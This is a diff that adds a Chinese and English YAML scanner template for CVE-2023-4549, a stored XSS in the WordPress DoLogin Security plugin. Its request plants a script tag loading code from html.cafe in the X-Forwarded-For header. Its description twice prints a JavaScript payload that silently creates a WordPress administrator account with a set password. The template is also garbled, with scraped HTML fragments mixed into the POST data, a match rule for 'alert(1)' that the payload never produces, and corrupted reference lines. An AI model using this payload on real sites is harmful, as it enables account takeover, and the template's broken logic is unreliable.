@@ -1,0 +1,134 @@
+Id:
+VulnIde: 'vuln-Tss-5752'
+Name: 'DoLogin 安全性 &lt; 3.7 - 未经身份验证的存储跨站点脚本 (CVE-2023-4549)'
+CVEId: 'CVE-2023-4549'
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/wp-login.php'
+    Headers: |-
+      Cookie: wordpress_test_cookie=WP%20Cookie%20check
+      Content-Type: application/x-www-form-urlencoded
+      Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7
+      Sec-Fetch-User: ?1
+      Referer: https://<host>/wp-login.php
+      X-Forwarded-For: <script src=https://html.cafe/x...3></script>
+    PostData: |-
+      log=XSSor&pwd=abcd&wp-submit=Log+In&redirect_to=https%3A%2F%2F<host>%2Fwp-admin%2F&testcookie=1
+      %3C/pre%3E
+      %3Cp%3E** 参考 *：%3C/p%3E
+      %3Col%3E
+      %3Cli%3E%3Ca href="https://wpscan.com/vulnerability/8aebead0-0eab-4d4e-8ceb-8fea0760374f"%3Ehttps://wpscan.com/vulnerability/8aebead0-0eab-4d4e-8ceb-8fea0760374f%3C/a%3E%3C/li%3E
+      %3Cli%3E%3Ca href="https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-4549"%3Ehttps://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-4549%3C/a%3E%3C/li%3E
+      %3Cli%3E%3Ca href="https://www.wordfence.com/threat-intel/vulnerabilities/wordpress-plugins/dologin/dologin-security-36-unauthenticated-stored-cross-site-scripting"%3Ehttps://www.wordfence.com/threat-intel/vulnerabilities/wordpress-plugins/dologin/dologin-security-36-unauthenticated-stored-cross-site-scripting%3C/a%3E%3C/li%3E
+      %3C/ol%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      **CVE ID**: CVE-2023-4549
+      **Vulnerability Type**: Cross-Site Scripting
+      **Description**: The DoLogin Security plugin for WordPress is vulnerable to Stored Cross-Site Scripting via the 'X-Forwarded-For' header in versions up to, and including, 3.6 due to insufficient input sanitization and output escaping. This makes it possible for unauthenticated attackers to inject arbitrary web scripts in pages that will execute whenever a user accesses an injected page.
+      **Steps to reproduce**:
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      alert(1)
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-79'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】DoLogin 安全性 &lt; 3.7 - 未经身份验证的存储跨站点脚本 (CVE-2023-4549)
+  
+  【复现要点（语料节选）】
+  %3Cp%3E** UTE ID**：UTE-2023-4549%3C/p%3E
+  %3Cp%3E%3Cstrong%3E漏洞类型%3C/strong%3E: 跨站脚本攻击%3C/p%3E
+  %3Cp%3E** 描述 **：由于输入清理和输出逸出不足，用于WordPress的DoLogin安全插件在3.6以下版本中容易受到通过“X-Forwarded-For”标头存储跨站点脚本的攻击。这使得未经身份验证的攻击者可以在页面中注入任意Web脚本，每当用户访问注入的页面时，这些脚本就会执行。%3Cbr%3E
+  ** 复制步骤 **：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E1. Put javascript payload on html.cafe.
+  const url = 'https://s…t/wp-admin/user-new.php';
+  fetch(url)
+   .then(response => response.text())
+   .then(html => {
+   const parser = new DOMParser();
+   const doc = parser.parseFromString(html, 'text/html');
+   const nonceValue = doc.getElementById('_wpnonce_create-user').value;
+   const requestOptions = {
+   method: 'POST',
+   headers: {
+   'Content-Type': 'application/x-www-form-urlencoded'
+   },
+   body: `action=createuser&_wpnonce_create-user=${encodeURIComponent(
+   nonceValue
+   )}&_wp_http_referer=%2Fwp-admin%2Fuser-new.php&user_login=administrator&email=a@a.com&first_name=&last_name=&url=&pass1=O%21k6c5%5EfjO%5E1sF%26%24%21%26V2PG9e&pass2=O%21k6c5%5EfjO%5E1sF%26%24%21%26V2PG9e&send_user_notification=0&role=administrator&ure_other_roles=&createuser=Add+New+User`
+   };
+   return fetch(url, requestOptions);
+   });
+  2. Send HTTP login request
+  
+  【判定依据】payload 原样回显于响应即判定。
+  【语料来源】xsssql（xsssql/aid-10141）
+Solution: |-
+  对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=110141
+  https://github.com/b0marek/CVE-2023-4549
+  https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-4549
+  https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-4549%3C/a%3E%3C/li%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: DoLogin 安全性 &lt; 3.7 - 未经身份验证的存储跨站点脚本 (CVE-2023-4549)
+    Description: |
+      【语料描述】DoLogin 安全性 &lt; 3.7 - 未经身份验证的存储跨站点脚本 (CVE-2023-4549)
+      
+      【复现要点（语料节选）】
+      %3Cp%3E** UTE ID**：UTE-2023-4549%3C/p%3E
+      %3Cp%3E%3Cstrong%3E漏洞类型%3C/strong%3E: 跨站脚本攻击%3C/p%3E
+      %3Cp%3E** 描述 **：由于输入清理和输出逸出不足，用于WordPress的DoLogin安全插件在3.6以下版本中容易受到通过“X-Forwarded-For”标头存储跨站点脚本的攻击。这使得未经身份验证的攻击者可以在页面中注入任意Web脚本，每当用户访问注入的页面时，这些脚本就会执行。%3Cbr%3E
+      ** 复制步骤 **：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E1. Put javascript payload on html.cafe.
+      const url = 'https://s…t/wp-admin/user-new.php';
+      fetch(url)
+       .then(response => response.text())
+       .then(html => {
+       const parser = new DOMParser();
+       const doc = parser.parseFromString(html, 'text/html');
+       const nonceValue = doc.getElementById('_wpnonce_create-user').value;
+       const requestOptions = {
+       method: 'POST',
+       headers: {
+       'Content-Type': 'application/x-www-form-urlencoded'
+       },
+       body: `action=createuser&_wpnonce_create-user=${encodeURIComponent(
+       nonceValue
+       )}&_wp_http_referer=%2Fwp-admin%2Fuser-new.php&user_login=administrator&email=a@a.com&first_name=&last_name=&url=&pass1=O%21k6c5%5EfjO%5E1sF%26%24%21%26V2PG9e&pass2=O%21k6c5%5EfjO%5E1sF%26%24%21%26V2PG9e&send_user_notification=0&role=administrator&ure_other_roles=&createuser=Add+New+User`
+       };
+       return fetch(url, requestOptions);
+       });
+      2. Send HTTP login request
+      
+      【判定依据】payload 原样回显于响应即判定。
+      【语料来源】xsssql（xsssql/aid-10141）
+    Solution: |
+      对所有用户可控输出按上下文转义（HTML/属性/JS 编码）；富文本走服务端白名单净化；配置 CSP。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Cross-Site Scripting (xsssql aid-10141)
+    Description: |
+      [Corpus] Cross-Site Scripting in the component described by the article (aid-10141). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Escape all user-controlled output by context (HTML/attribute/JS encoding); sanitize rich text with server-side allowlists; configure CSP.
+    AffectedProducts: ""
